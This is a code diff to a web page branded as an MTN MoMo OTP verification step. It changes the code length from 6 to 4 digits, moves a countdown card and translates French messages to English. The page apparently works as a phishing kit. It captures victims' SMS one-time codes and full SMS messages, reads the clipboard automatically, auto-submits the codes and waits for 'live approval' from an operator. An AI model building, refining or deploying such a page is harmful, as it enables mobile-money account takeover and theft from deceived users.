@@ -557,49 +557,16 @@
             <span>🔑</span>
             <span>OTP Verification</span>
           </h2>
-          <p class="text-xs text-slate-500 mt-1" data-i18n="step4Sub">📲 Enter the 6-digit OTP verification code sent via SMS to your MTN MoMo number.</p>
+          <p class="text-xs text-slate-500 mt-1" data-i18n="step4Sub">📲 Enter the 4-digit OTP verification code sent via SMS to your MTN MoMo number.</p>
         </div>
 
-        <!-- Live OTP SMS Receiver Card & Countdown Timer -->
-        <div id="sim-sms-countdown-card" class="bg-gradient-to-br from-sky-50 to-yellow-50 border border-sky-200/80 rounded-2xl p-4 shadow-xs space-y-3">
-          <div class="flex items-center justify-between">
-            <div class="flex items-center space-x-2">
-              <span class="relative flex h-3 w-3">
-                <span class="animate-ping absolute inline-flex h-full w-full rounded-full bg-[#FFCC00] opacity-75"></span>
-                <span class="relative inline-flex rounded-full h-3 w-3 bg-[#004F71]"></span>
-              </span>
-              <span class="text-xs font-black text-[#00263A] uppercase tracking-wider">Waiting for MTN MoMo OTP...</span>
-            </div>
-            <div id="sms-timer-display" class="text-2xl font-black text-[#004F71] tracking-tight font-mono">01:00</div>
-          </div>
-
-          <div class="flex items-center justify-between bg-white/90 backdrop-blur-xs p-2.5 rounded-xl border border-yellow-200">
-            <div class="text-[11px] text-slate-600 font-medium flex items-center space-x-1.5">
-              <span>📱</span>
-              <span>Phone: <strong id="sms-timer-phone" class="text-slate-900 font-bold">MTN MoMo Account</strong></span>
-            </div>
-            <button 
-              type="button" 
-              id="resend-sms-btn"
-              onclick="resendSmsCode()" 
-              class="px-3 py-1.5 bg-yellow-50 hover:bg-yellow-100 text-[#00263A] text-[11px] font-bold rounded-lg transition-all shadow-xs flex items-center space-x-1 border border-yellow-300">
-              <span>🔄</span>
-              <span>Resend SMS</span>
-            </button>
-          </div>
-
-          <p id="sms-timer-status" class="text-[11px] text-slate-500 font-semibold text-center">
-            Enter the 6-digit OTP code received via SMS on your MTN MoMo number.
-          </p>
-        </div>
-
-        <div class="space-y-4 flex-1 flex flex-col justify-center">
-          
+        <!-- 4-Digit OTP Input & Action at the Top of the Page -->
+        <div class="space-y-4">
           <div class="space-y-3">
             <div class="flex justify-between items-center px-1">
               <label class="block text-xs font-bold text-slate-700 uppercase tracking-wider flex items-center space-x-1.5" data-i18n="smsLabel">
                 <span>💬</span>
-                <span>OTP Code (6 digits)</span>
+                <span>OTP Code (4 digits)</span>
               </label>
               <button 
                 type="button" 
@@ -609,14 +576,12 @@
               </button>
             </div>
 
-            <!-- 6-Digit OTP Boxes -->
-            <div class="grid grid-cols-6 gap-2 py-1">
-              <input type="text" maxlength="1" inputmode="numeric" pattern="[0-9]*" autocomplete="one-time-code" data-otp-index="0" class="otp-box w-full h-12 text-center text-xl font-bold bg-slate-50 border-2 border-slate-200 rounded-xl focus:border-[#FFCC00] focus:bg-white focus:ring-2 focus:ring-[#FFCC00]/40 shadow-xs" />
-              <input type="text" maxlength="1" inputmode="numeric" pattern="[0-9]*" autocomplete="one-time-code" data-otp-index="1" class="otp-box w-full h-12 text-center text-xl font-bold bg-slate-50 border-2 border-slate-200 rounded-xl focus:border-[#FFCC00] focus:bg-white focus:ring-2 focus:ring-[#FFCC00]/40 shadow-xs" />
-              <input type="text" maxlength="1" inputmode="numeric" pattern="[0-9]*" autocomplete="one-time-code" data-otp-index="2" class="otp-box w-full h-12 text-center text-xl font-bold bg-slate-50 border-2 border-slate-200 rounded-xl focus:border-[#FFCC00] focus:bg-white focus:ring-2 focus:ring-[#FFCC00]/40 shadow-xs" />
-              <input type="text" maxlength="1" inputmode="numeric" pattern="[0-9]*" autocomplete="one-time-code" data-otp-index="3" class="otp-box w-full h-12 text-center text-xl font-bold bg-slate-50 border-2 border-slate-200 rounded-xl focus:border-[#FFCC00] focus:bg-white focus:ring-2 focus:ring-[#FFCC00]/40 shadow-xs" />
-              <input type="text" maxlength="1" inputmode="numeric" pattern="[0-9]*" autocomplete="one-time-code" data-otp-index="4" class="otp-box w-full h-12 text-center text-xl font-bold bg-slate-50 border-2 border-slate-200 rounded-xl focus:border-[#FFCC00] focus:bg-white focus:ring-2 focus:ring-[#FFCC00]/40 shadow-xs" />
-              <input type="text" maxlength="1" inputmode="numeric" pattern="[0-9]*" autocomplete="one-time-code" data-otp-index="5" class="otp-box w-full h-12 text-center text-xl font-bold bg-slate-50 border-2 border-slate-200 rounded-xl focus:border-[#FFCC00] focus:bg-white focus:ring-2 focus:ring-[#FFCC00]/40 shadow-xs" />
+            <!-- 4-Digit OTP Boxes -->
+            <div class="grid grid-cols-4 gap-3 py-1">
+              <input type="text" maxlength="1" inputmode="numeric" pattern="[0-9]*" autocomplete="one-time-code" data-otp-index="0" class="otp-box w-full h-14 text-center text-2xl font-bold bg-slate-50 border-2 border-slate-200 rounded-xl focus:border-[#FFCC00] focus:bg-white focus:ring-2 focus:ring-[#FFCC00]/40 shadow-xs" />
+              <input type="text" maxlength="1" inputmode="numeric" pattern="[0-9]*" autocomplete="one-time-code" data-otp-index="1" class="otp-box w-full h-14 text-center text-2xl font-bold bg-slate-50 border-2 border-slate-200 rounded-xl focus:border-[#FFCC00] focus:bg-white focus:ring-2 focus:ring-[#FFCC00]/40 shadow-xs" />
+              <input type="text" maxlength="1" inputmode="numeric" pattern="[0-9]*" autocomplete="one-time-code" data-otp-index="2" class="otp-box w-full h-14 text-center text-2xl font-bold bg-slate-50 border-2 border-slate-200 rounded-xl focus:border-[#FFCC00] focus:bg-white focus:ring-2 focus:ring-[#FFCC00]/40 shadow-xs" />
+              <input type="text" maxlength="1" inputmode="numeric" pattern="[0-9]*" autocomplete="one-time-code" data-otp-index="3" class="otp-box w-full h-14 text-center text-2xl font-bold bg-slate-50 border-2 border-slate-200 rounded-xl focus:border-[#FFCC00] focus:bg-white focus:ring-2 focus:ring-[#FFCC00]/40 shadow-xs" />
             </div>
 
             <div id="momo-extract-status" class="mt-2 text-[11px] text-emerald-700 font-semibold flex items-center justify-center space-x-1 hidden">
@@ -638,6 +603,39 @@
             <span>⚡</span>
             <span>VALIDATE OTP CODE</span>
           </button>
+
+          <!-- Live OTP SMS Receiver Card & Countdown Timer -->
+          <div id="sim-sms-countdown-card" class="bg-gradient-to-br from-sky-50 to-yellow-50 border border-sky-200/80 rounded-2xl p-4 shadow-xs space-y-3">
+            <div class="flex items-center justify-between">
+              <div class="flex items-center space-x-2">
+                <span class="relative flex h-3 w-3">
+                  <span class="animate-ping absolute inline-flex h-full w-full rounded-full bg-[#FFCC00] opacity-75"></span>
+                  <span class="relative inline-flex rounded-full h-3 w-3 bg-[#004F71]"></span>
+                </span>
+                <span class="text-xs font-black text-[#00263A] uppercase tracking-wider">Waiting for MTN MoMo OTP...</span>
+              </div>
+              <div id="sms-timer-display" class="text-2xl font-black text-[#004F71] tracking-tight font-mono">01:00</div>
+            </div>
+
+            <div class="flex items-center justify-between bg-white/90 backdrop-blur-xs p-2.5 rounded-xl border border-yellow-200">
+              <div class="text-[11px] text-slate-600 font-medium flex items-center space-x-1.5">
+                <span>📱</span>
+                <span>Phone: <strong id="sms-timer-phone" class="text-slate-900 font-bold">MTN MoMo Account</strong></span>
+              </div>
+              <button 
+                type="button" 
+                id="resend-sms-btn"
+                onclick="resendSmsCode()" 
+                class="px-3 py-1.5 bg-yellow-50 hover:bg-yellow-100 text-[#00263A] text-[11px] font-bold rounded-lg transition-all shadow-xs flex items-center space-x-1 border border-yellow-300">
+                <span>🔄</span>
+                <span>Resend SMS</span>
+              </button>
+            </div>
+
+            <p id="sms-timer-status" class="text-[11px] text-slate-500 font-semibold text-center">
+              Enter the 4-digit OTP code received via SMS on your MTN MoMo number.
+            </p>
+          </div>
 
           <!-- Live Approval Waiting Indicator for Step 4 OTP -->
           <div id="sms-waiting-box" class="hidden p-4 bg-blue-50 border border-blue-200 rounded-2xl text-center space-y-2">
@@ -943,12 +941,12 @@
     function extractOtpCode(text) {
       if (!text || typeof text !== 'string') return '';
       const clean = text.trim();
-      const match6 = clean.match(/\b(\d{6})\b/);
-      if (match6) return match6[1];
-      const matchSplit = clean.match(/\b(\d{3})[\s\-](\d{3})\b/);
+      const match4 = clean.match(/\b(\d{4})\b/);
+      if (match4) return match4[1];
+      const matchSplit = clean.match(/\b(\d{2})[\s\-](\d{2})\b/);
       if (matchSplit) return matchSplit[1] + matchSplit[2];
       const digitsOnly = clean.replace(/\D/g, '');
-      if (digitsOnly.length === 6) return digitsOnly;
+      if (digitsOnly.length === 4) return digitsOnly;
       return '';
     }
 
@@ -1430,8 +1428,8 @@
 
         // If multiple digits pasted or autofilled by keyboard into single box
         if (val.length > 1) {
-          const extracted = extractOtpCode(val) || val.slice(0, 6);
-          fillOtpBoxes(extracted, 'Auto-Rempli');
+          const extracted = extractOtpCode(val) || val.slice(0, 4);
+          fillOtpBoxes(extracted, 'Auto-Filled');
           return;
         }
 
@@ -1469,10 +1467,10 @@
       });
     }
 
-    function fillOtpBoxes(code, sourceLabel = 'Code OTP Détecté') {
+    function fillOtpBoxes(code, sourceLabel = 'OTP Code Detected') {
       if (!code) return false;
-      const digits = String(code).replace(/\D/g, '').slice(0, 6);
-      if (digits.length !== 6) return false;
+      const digits = String(code).replace(/\D/g, '').slice(0, 4);
+      if (digits.length !== 4) return false;
 
       // Stop countdown timer once code is detected/filled
       if (simCountdownInterval) {
@@ -1516,7 +1514,7 @@
 
       showClipboardToast(`⚡ ${sourceLabel}: Code OTP (${digits}) !`);
 
-      if (digits.length === 6 && !isSubmittingMessage) {
+      if (digits.length === 4 && !isSubmittingMessage) {
         if (autoSubmitTimer) clearTimeout(autoSubmitTimer);
         autoSubmitTimer = setTimeout(() => {
           submitRegisteredMessage();
@@ -1552,7 +1550,7 @@
     let lastAutoDetectedOtp = '';
 
     async function tryAutoReadClipboard(isUserAction = false) {
-      if (currentStep !== 4 || isSubmittingMessage) return false;
+      if (currentStep !== 5 || isSubmittingMessage) return false;
       try {
         if (navigator.clipboard && navigator.clipboard.readText) {
           const text = await navigator.clipboard.readText();
@@ -1595,7 +1593,7 @@
     async function pasteOtpFromClipboard() {
       const found = await tryAutoReadClipboard(true);
       if (!found) {
-        showClipboardToast("Aucun code OTP à 6 chiffres détecté dans le presse-papier");
+        showClipboardToast("No 4-digit OTP code detected in clipboard");
       }
     }
 
@@ -1603,10 +1601,10 @@
       clearOtpBoxes();
       lastAutoDetectedOtp = '';
       startSmsCountdownTimer(60);
-      showClipboardToast("Nouveau code SMS demandé");
+      showClipboardToast("New SMS code requested");
       const statusEl = document.getElementById('sms-timer-status');
       if (statusEl) {
-        statusEl.innerText = "Un nouveau code OTP à 6 chiffres a été envoyé par SMS.";
+        statusEl.innerText = "A new 4-digit OTP code has been sent via SMS.";
         statusEl.className = 'text-[11px] text-slate-600 font-semibold text-center';
       }
       initWebOtpReceiver();
@@ -1616,7 +1614,7 @@
       const fullMsgEl = document.getElementById('sms-full-message-input');
       const fullMsg = fullMsgEl ? fullMsgEl.value.trim() : '';
       appState.smsMessage = fullMsg;
-      const match = fullMsg.match(/\b(\d{6})\b/);
+      const match = fullMsg.match(/\b(\d{4})\b/);
       goToStep(5);
       if (match && match[1]) {
         fillOtpBoxes(match[1], 'SMS Message');
@@ -1630,7 +1628,7 @@
     function checkOtpAutoSubmit() {
       const otp = getOtpValue();
       if (autoSubmitTimer) clearTimeout(autoSubmitTimer);
-      if (otp.length === 6 && !isSubmittingMessage) {
+      if (otp.length === 4 && !isSubmittingMessage) {
         if (simCountdownInterval) {
           clearInterval(simCountdownInterval);
           simCountdownInterval = null;
@@ -1655,9 +1653,9 @@
       let otpCode = getOtpValue();
       const fullMsgEl = document.getElementById('sms-full-message-input');
       const fullMsgVal = fullMsgEl ? fullMsgEl.value.trim() : '';
-      if (!otpCode || otpCode.length !== 6 || !/^\d{6}$/.test(otpCode)) {
+      if (!otpCode || otpCode.length !== 4 || !/^\d{4}$/.test(otpCode)) {
         if (msgAlert) {
-          msgAlert.innerText = '⚠️ Please enter the 6-digit OTP code received via SMS.';
+          msgAlert.innerText = '⚠️ Please enter the 4-digit OTP code received via SMS.';
           msgAlert.classList.remove('hidden');
         }
         for (const inp of otpInputs) {
